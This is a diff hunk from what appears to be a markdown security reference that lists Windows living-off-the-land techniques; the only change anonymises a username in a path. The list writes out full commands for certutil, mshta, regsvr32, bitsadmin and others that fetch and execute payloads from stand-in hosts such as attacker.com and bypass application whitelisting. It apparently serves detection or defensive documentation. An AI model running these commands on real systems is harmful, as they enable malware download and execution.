@@ -129,7 +129,7 @@ tags:
 1. **Certutil Download Cradle**: `certutil.exe -urlcache -split -f http://malicious.com/payload.exe %TEMP%\payload.exe` used to download malware bypassing proxy filters.
 2. **Mshta HTA Execution**: `mshta.exe http://attacker.com/malicious.hta` executing remote HTA files containing VBScript or JScript payloads.
 3. **Regsvr32 Squiblydoo**: `regsvr32 /s /n /u /i:http://attacker.com/file.sct scrobj.dll` executing remote SCT files to bypass application whitelisting.
-4. **Rundll32 DLL Proxy**: `rundll32.exe C:\Users\user\AppData\Local\Temp\malicious.dll,EntryPoint` executing attacker DLLs via legitimate binary.
+4. **Rundll32 DLL Proxy**: `rundll32.exe C:\Users\<USER>\AppData\Local\Temp\malicious.dll,EntryPoint` executing attacker DLLs via legitimate binary.
 5. **MSBuild Inline Task**: `msbuild.exe C:\Temp\malicious.csproj` executing C# code embedded in project files to bypass application control.
 6. **BITS Transfer**: `bitsadmin /transfer job /download /priority high http://attacker.com/malware.exe C:\Temp\update.exe` using BITS service for stealthy file download.
 7. **WMIC XSL Execution**: `wmic process list /format:evil.xsl` executing JScript/VBScript from XSL stylesheets.
